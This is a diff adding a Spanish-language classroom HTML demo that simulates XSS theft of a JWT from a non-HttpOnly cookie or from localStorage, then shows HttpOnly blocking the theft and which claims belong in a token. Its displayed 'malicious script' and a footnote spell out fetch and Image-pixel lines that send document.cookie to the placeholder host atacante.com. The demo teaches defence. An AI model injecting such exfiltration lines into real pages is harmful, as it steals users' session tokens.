@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Simulación de Ataque - Robo de Token</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      font-family: system-ui, -apple-system, sans-serif;
+      background: #0f172a;
+      color: #e2e8f0;
+      margin: 0;
+      padding: 24px;
+      line-height: 1.5;
+    }
+    main { max-width: 860px; margin: 0 auto; }
+    h1 { font-size: 1.4rem; }
+    h2 { font-size: 1.05rem; margin-top: 28px; color: #94a3b8; }
+    .card {
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      padding: 16px;
+      margin-top: 12px;
+    }
+    button {
+      background: #3b82f6;
+      color: #fff;
+      border: 0;
+      border-radius: 8px;
+      padding: 8px 14px;
+      margin: 6px 6px 0 0;
+      cursor: pointer;
+      font-size: 0.9rem;
+    }
+    button.attack { background: #ef4444; }
+    button.reset { background: #64748b; }
+    button:disabled { opacity: 0.5; cursor: not-allowed; }
+    pre {
+      background: #0f172a;
+      border: 1px solid #334155;
+      border-radius: 8px;
+      padding: 12px;
+      overflow-x: auto;
+      font-size: 0.82rem;
+      white-space: pre-wrap;
+      word-break: break-all;
+    }
+    .ok { color: #4ade80; }
+    .bad { color: #f87171; }
+    .muted { color: #94a3b8; font-size: 0.85rem; }
+    .token { color: #fbbf24; word-break: break-all; }
+    table { border-collapse: collapse; width: 100%; margin-top: 8px; }
+    th, td { border: 1px solid #334155; padding: 8px; text-align: left; font-size: 0.85rem; }
+    th { background: #334155; }
+    .payload-grid { display: grid; gap: 6px; margin-top: 8px; }
+    .payload-grid div { background: #0f172a; border: 1px solid #334155; border-radius: 6px; padding: 8px; font-size: 0.85rem; }
+  </style>
+</head>
+<body>
+  <main>
+    <h1>Simulación de Ataque: robo de token por XSS</h1>
+    <p class="muted">
+      Demo educativa para la clase. Muestra por qué una cookie sin <b>HttpOnly</b>
+      (o un token en <b>localStorage</b>) es robable por un script malicioso, y cómo
+      <b>HttpOnly</b> bloquea la lectura desde JavaScript.
+    </p>
+
+    <section>
+      <h2>Paso 1 - Generar el token (fingimos que el usuario se loguea)</h2>
+      <div class="card">
+        <button id="btnSetCookie">Crear cookie SIN HttpOnly (insegura)</button>
+        <button id="btnSetTokenLs">Guardar token en localStorage</button>
+        <button id="btnReset" class="reset">Limpiar todo</button>
+        <pre id="statusLog">Aún no hay nada guardado. Hacé clic en los botones de arriba.</pre>
+      </div>
+    </section>
+
+    <section>
+      <h2>Paso 2 - Ejecutar el "script malicioso" (XSS)</h2>
+      <div class="card">
+        <p class="muted">
+          Imaginá que este código se inyectó en la página por una vulnerabilidad XSS
+          (por ejemplo, un campo de comentario sin sanitizar).
+        </p>
+        <pre id="maliciousCode"></pre>
+        <button id="btnAttack" class="attack">Ejecutar ataque</button>
+        <pre id="attackLog">Presioná "Ejecutar ataque" para ver qué roba el script.</pre>
+      </div>
+    </section>
+
+    <section>
+      <h2>Paso 3 - La solución: cookie con HttpOnly</h2>
+      <div class="card">
+        <p class="muted">
+          <b>HttpOnly</b> solo puede fijarse desde el servidor con el header
+          <code>Set-Cookie</code>. Acá lo simulamos marcando la cookie como "protegida".
+        </p>
+        <pre id="setCookieExample"></pre>
+        <button id="btnMarkHttpOnly">Marcar cookie existente como HttpOnly (simulado)</button>
+        <button id="btnAttack2" class="attack">Re-ejecutar ataque</button>
+        <pre id="attackLog2">Repetí el ataque con HttpOnly activado.</pre>
+      </div>
+    </section>
+
+    <section>
+      <h2>Paso 4 - Anatomía del payload robado (taller de claims)</h2>
+      <div class="card" id="payloadCard" style="display:none;">
+        <p>El atacante decodifica el token en jwt.io (no necesita el secreto):</p>
+        <div class="payload-grid" id="payloadGrid"></div>
+        <table>
+          <tr><th>Claim</th><th>¿Debería ir?</th><th>Por qué</th></tr>
+          <tr><td>sub, exp, iat, jti, role</td><td class="ok">Sí</td><td>Identificación y autorización mínima</td></tr>
+          <tr><td>password, email personal, datos bancarios</td><td class="bad">No</td><td>El payload se lee sin firma: NO es cifrado</td></tr>
+        </table>
+      </div>
+    </section>
+
+    <p class="muted" style="margin-top: 24px;">
+      Exfiltración real (solo explicar, NO ejecutar):<br>
+      <code>fetch("https://atacante.com/collect?c=" + document.cookie)</code><br>
+      <code>new Image().src = "https://atacante.com/pixel.png?c=" + document.cookie</code>
+    </p>
+  </main>
+
+  <script>
+    // Un JWT de ejemplo (solo para demo; HS256 no es obligatorio acá)
+    const DEMO_JWT =
+      "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9." +
+      "eyJzdWIiOiI2NWYwYTliMmMxZGUxMjM0NTY3ODlhYmMiLCJyb2xlIjoidXNlciIsImlhdCI6MTcyMDAwMDAwMCwiZXhwIjoxNzIwMDAwOTAwLCJqdGkiOiI0Y2Y5LWEyZjctYmQ0ZCJ9." +
+      "Q3Fha1NpZ25hdHVyYUVqZW1wbG9QYXJhTGEgQ2xhc2Uu";
+
+    // Payload decodificado (base64url -> texto) para mostrar la anatomía
+    function decodePayload(jwt) {
+      const parts = jwt.split(".");
+      const b64 = parts[1].replace(/-/g, "+").replace(/_/g, "/");
+      return JSON.parse(decodeURIComponent(escape(atob(b64))));
+    }
+
+    const state = {
+      cookieHttpOnly: false,   // simula el atributo HttpOnly
+      localStorageToken: null,
+    };
+
+    const statusLog = document.getElementById("statusLog");
+    const attackLog = document.getElementById("attackLog");
+    const attackLog2 = document.getElementById("attackLog2");
+    const maliciousCode = document.getElementById("maliciousCode");
+    const setCookieExample = document.getElementById("setCookieExample");
+    const btnSetCookie = document.getElementById("btnSetCookie");
+    const btnSetTokenLs = document.getElementById("btnSetTokenLs");
+    const btnReset = document.getElementById("btnReset");
+    const btnMarkHttpOnly = document.getElementById("btnMarkHttpOnly");
+    const btnAttack = document.getElementById("btnAttack");
+    const btnAttack2 = document.getElementById("btnAttack2");
+    const payloadCard = document.getElementById("payloadCard");
+    const payloadGrid = document.getElementById("payloadGrid");
+
+    maliciousCode.textContent =
+      "// Script malicioso inyectado por XSS\n" +
+      "document.cookie;               // lee cookies legibles por JS\n" +
+      "localStorage.getItem('token'); // lee tokens de localStorage\n" +
+      "fetch('https://atacante.com/collect?c=' + document.cookie);\n" +
+      "new Image().src = 'https://atacante.com/pixel.png?c=' + document.cookie;";
+
+    setCookieExample.textContent =
+      "// Cómo debería fijarse la cookie desde el servidor (Express):\n" +
+      "res.cookie('access_token', token, {\n" +
+      "  httpOnly: true,   // <-- invisible para JavaScript\n" +
+      "  secure: true,     // solo HTTPS\n" +
+      "  sameSite: 'lax',  // mitiga CSRF\n" +
+      "  maxAge: 15 * 60 * 1000\n" +
+      "});";
+
+    function renderStatus() {
+      const hasCookie = document.cookie.includes("access_token");
+      const lines = [];
+      lines.push(hasCookie ? "Cookie 'access_token' creada (sin HttpOnly): legible por JS." : "Sin cookie legible por JS en este navegador.");
+      lines.push(state.cookieHttpOnly ? "Cookie HttpOnly ACTIVA (simulada): la guarda el navegador y se envía en cada request, pero JS NO la puede leer." : "Sin cookie HttpOnly.");
+      lines.push(state.localStorageToken ? "localStorage['token'] guardado: legible por JS." : "Sin token en localStorage.");
+      statusLog.textContent = lines.join("\n");
+    }
+
+    function renderPayload(jwt) {
+      const data = decodePayload(jwt);
+      payloadGrid.innerHTML = "";
+      Object.entries(data).forEach(([k, v]) => {
+        const div = document.createElement("div");
+        div.innerHTML = "<b>" + k + ":</b> <span class='token'>" + v + "</span>";
+        payloadGrid.appendChild(div);
+      });
+      payloadCard.style.display = "block";
+    }
+
+    btnSetCookie.addEventListener("click", async () => {
+      await fetch("/api/sessions/demo/cookie?httpOnly=0");
+      state.cookieHttpOnly = false;
+      renderStatus();
+      attackLog.textContent = "Cookie creada sin HttpOnly (la fijó el servidor). Ejecutá el ataque.";
+      attackLog2.textContent = "Cookie creada sin HttpOnly. Repetí el ataque con HttpOnly activado.";
+    });
+
+    btnSetTokenLs.addEventListener("click", () => {
+      localStorage.setItem("token", DEMO_JWT);
+      state.localStorageToken = true;
+      renderStatus();
+      attackLog.textContent = "Token guardado en localStorage. Ejecutá el ataque.";
+    });
+
+    btnReset.addEventListener("click", () => {
+      document.cookie = "access_token=; path=/; expires=Thu, 01 Jan 1970 00:00:00 GMT";
+      localStorage.removeItem("token");
+      state.cookieHttpOnly = false;
+      state.localStorageToken = false;
+      renderStatus();
+      attackLog.textContent = "Sin datos para robar.";
+      attackLog2.textContent = "Sin datos para robar.";
+      payloadCard.style.display = "none";
+    });
+
+    btnMarkHttpOnly.addEventListener("click", async () => {
+      // El servidor re-emite la cookie con Set-Cookie: ...; HttpOnly
+      // -> el navegador la reemplaza y la conserva (se envía en cada request),
+      // pero desaparece de document.cookie porque JavaScript ya no la ve.
+      await fetch("/api/sessions/demo/cookie?httpOnly=1");
+      state.cookieHttpOnly = true;
+      renderStatus();
+      attackLog2.textContent = "Cookie re-emitida con HttpOnly por el servidor. El navegador la conserva, pero JS ya no la ve. Ejecutá el ataque de nuevo.";
+    });
+
+    // El "ataque": lee todo lo que JS puede leer
+    function performAttack() {
+      const stolen = {
+        cookie: document.cookie,
+        local: localStorage.getItem("token"),
+      };
+
+      const lines = [];
+      lines.push("document.cookie -> " + (stolen.cookie ? stolen.cookie : "(vacío)"));
+      lines.push("localStorage.getItem('token') -> " + (stolen.local ? stolen.local : "(nulo)"));
+
+      if (stolen.cookie || stolen.local) {
+        lines.push("");
+        lines.push("EXFILTRADO: token enviado a https://atacante.com/collect?c=...");
+        const leaked = stolen.cookie.match(/access_token=([^;]+)/);
+        const token = leaked ? leaked[1] : stolen.local;
+        lines.push("Token robado: " + token);
+        if (token) renderPayload(token);
+      } else {
+        lines.push("");
+        if (state.cookieHttpOnly) {
+          lines.push("La cookie HttpOnly sigue viajando en cada request (el navegador la envía sola), pero el script NO pudo leerla.");
+          lines.push("HttpOnly bloqueó el robo del token.");
+        } else {
+          lines.push("El atacante NO encontró nada.");
+        }
+      }
+      return lines.join("\n");
+    }
+
+    btnAttack.addEventListener("click", () => {
+      attackLog.textContent = performAttack();
+    });
+
+    btnAttack2.addEventListener("click", () => {
+      attackLog2.textContent = performAttack();
+    });
+
+    renderStatus();
+  </script>
+</body>
+</html>
